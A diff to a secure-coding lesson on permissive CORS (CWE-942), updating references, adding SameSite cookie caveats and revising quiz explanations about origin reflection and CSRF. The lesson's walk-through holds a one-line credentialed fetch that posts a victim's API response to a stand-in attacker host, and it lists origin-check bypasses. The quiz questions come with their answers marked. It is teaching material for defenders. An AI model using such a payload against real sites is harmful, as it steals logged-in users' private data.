@@ -3,9 +3,11 @@
   https://portswigger.net/research/exploiting-cors-misconfigurations-for-bitcoins-and-bounties (James Kettle, AppSec USA 2016: bitcoin exchange reflecting any origin with credentials and leaking the user's API key, patched about 20 minutes after the report; a second exchange trusting any origin that started with its own domain; "null" origin via sandboxed iframes; Vary: Origin)
   https://portswigger.net/web-security/cors (origin reflection, null origin, trusted subdomains with XSS, trusted http:// origins)
   https://cheatsheetseries.owasp.org/cheatsheets/CORS_Security_Cheat_Sheet.html (exact allowlists, don't trust all subdomains)
-  https://nvd.nist.gov/vuln/detail/CVE-2025-53092 (Strapi before 5.20.0 reflected the Origin header by default; fixed in 5.20.0)
+  https://github.com/strapi/strapi/security/advisories/GHSA-9329-mxxw-qwf8 (CVE-2025-53092: Strapi's default CORS config, origin '*' with credentials: true, reflects the Origin; the advisory says 5.20.0 changed how a configured origin list is matched but not the default, and recommends an explicit origin list)
   https://nvd.nist.gov/vuln/detail/CVE-2025-51605 (Shopizer 3.2.7: same pattern, Origin echoed with credentials enabled)
   https://fetch.spec.whatwg.org/#http-cors-protocol (credentialed responses can't use "*"; the browser compares the echoed origin)
+  https://www.chromium.org/updates/same-site (Chrome treats cookies without SameSite as Lax; cross-site cookies need SameSite=None; Secure)
+  https://privacysandbox.google.com/blog/update-on-plans-for-privacy-sandbox-technologies (Chrome keeps allowing third-party cookies by default)
 -->
 # CWE-942
 order: 38
@@ -22,7 +24,7 @@ A walk-through: Alice is logged in to `app.example.com`, whose API at `/api/me` 
 
 `fetch("https://app.example.com/api/me", {credentials: "include"}).then(r => r.text()).then(t => navigator.sendBeacon("https://cute-cats.example/loot", t))`
 
-The browser sends the request with Alice's cookie and `Origin: https://cute-cats.example`. The server echoes that origin and adds `Allow-Credentials: true`. The browser checks the reply, sees its own origin named, and hands the body to Mallory's script, which posts it home. Unlike CSRF, Mallory doesn't just *trigger* an action, she *reads* the answer.
+The browser sends the request with Alice's cookie and `Origin: https://cute-cats.example`. (For a cross-site request like this one, that needs a session cookie marked `SameSite=None`, which APIs called from other sites use, and a browser that doesn't block third-party cookies. A trusted subdomain such as `blog.example.com` is same-site, so it gets even `SameSite=Lax` cookies.) The server echoes that origin and adds `Allow-Credentials: true`. The browser checks the reply, sees its own origin named, and hands the body to Mallory's script, which posts it home. Unlike CSRF, Mallory doesn't just *trigger* an action, she *reads* the answer.
 
 Hand-written checks fail in the same way: `origin.endsWith("example.com")` also lets in `https://evilexample.com`, `startsWith("https://example.com")` lets in `https://example.com.evil.net`, and allowing the origin `null` lets in any page that puts itself in a sandboxed iframe.
 
@@ -31,7 +33,7 @@ Anything the logged-in user can *see* through the API, any website they visit ca
 
 A real case: in his 2016 research *Exploiting CORS misconfigurations for Bitcoins and bounties*, **James Kettle** of PortSwigger found a bitcoin exchange whose API reflected any origin with credentials. Any web page a logged-in user visited could read the user's private API key and, with it, move their bitcoins. The exchange fixed it about 20 minutes after his report. A second exchange trusted every origin that *started* with its own domain name, so a domain the attacker registered with that prefix was trusted too.
 
-The pattern hasn't gone away: in 2025, **Strapi** (CVE-2025-53092, fixed in 5.20.0) and **Shopizer** (CVE-2025-51605) were both found reflecting the request's `Origin` with credentials allowed.
+The pattern hasn't gone away: in 2025, **Strapi** (CVE-2025-53092) and **Shopizer** (CVE-2025-51605) were both found reflecting the request's `Origin` with credentials allowed. In Strapi this is the default CORS configuration, and according to the advisory upgrading doesn't change that default: the fix is to configure an explicit list of origins.
 
 ## Prevention
 - Keep an explicit allowlist of full origins (scheme, host and port, e.g. `https://app.example.com`) and compare with exact string equality. Never echo the `Origin` header back unchecked.
@@ -48,7 +50,7 @@ Q: Why do so many vulnerable apps copy the request's `Origin` into `Access-Contr
 - [x] Because browsers refuse to give the response to the page when `*` is combined with credentials, and echoing the origin makes that error go away
 - [ ] Because `*` only works for GET requests
 - [ ] Because the CORS specification requires the origin to be echoed
-> With `Allow-Credentials: true`, browsers ignore `*` and require the exact origin of the calling page. Echoing the request's `Origin` "fixes" the console error, and in doing so allows every website on the internet to read responses with the user's cookies. Speed and HTTP methods have nothing to do with it, and the spec says to name the origins you *trust*, not whichever one asked.
+> For a request sent with credentials, browsers reject `*` and require the exact origin of the calling page. Echoing the request's `Origin` "fixes" the console error, and in doing so allows every website on the internet to read responses with the user's cookies. Speed and HTTP methods have nothing to do with it, and the spec says to name the origins you *trust*, not whichever one asked.
 
 Q: An API allows an origin if `origin.endsWith("example.com")`. Which origin gets in that shouldn't?
 - [ ] `https://app.example.com`
@@ -66,10 +68,10 @@ Q: A developer adds `null` to the CORS allowlist so that pages opened from local
 
 Q: The API's CORS policy only allows `https://app.example.com`. Does that protect `POST /account/email` from CSRF?
 - [ ] Yes, because CORS blocks all cross-origin requests that aren't allowed
-- [x] No, because CORS decides who can read responses; a cross-site form POST is still sent with the user's cookies
+- [x] No, because CORS decides who can read responses; it doesn't stop a cross-site form POST from being sent
 - [ ] Yes, as long as `Access-Control-Allow-Credentials` is not set
 - [ ] No, because CORS only applies to GET requests
-> CORS relaxes the read side of the same-origin policy. It doesn't stop the browser from *sending* simple requests such as form POSTs, and the server will act on them before any CORS header is looked at. A tight CORS policy and CSRF protection are two separate controls, and you need both.
+> CORS relaxes the read side of the same-origin policy. It doesn't stop the browser from *sending* simple requests such as form POSTs, and a server that only adds CORS headers to its responses still acts on them. Whether the user's cookie goes along is decided by its `SameSite` attribute, not by CORS. A tight CORS policy and CSRF protection are two separate controls, and you need both.
 
 Q: Your API trusts every origin matching `https://*.example.com` with credentials. The marketing team runs a blog at `blog.example.com` with an old plugin that has a stored XSS bug. What follows?
 - [ ] Nothing, since the blog doesn't have access to the API's cookies
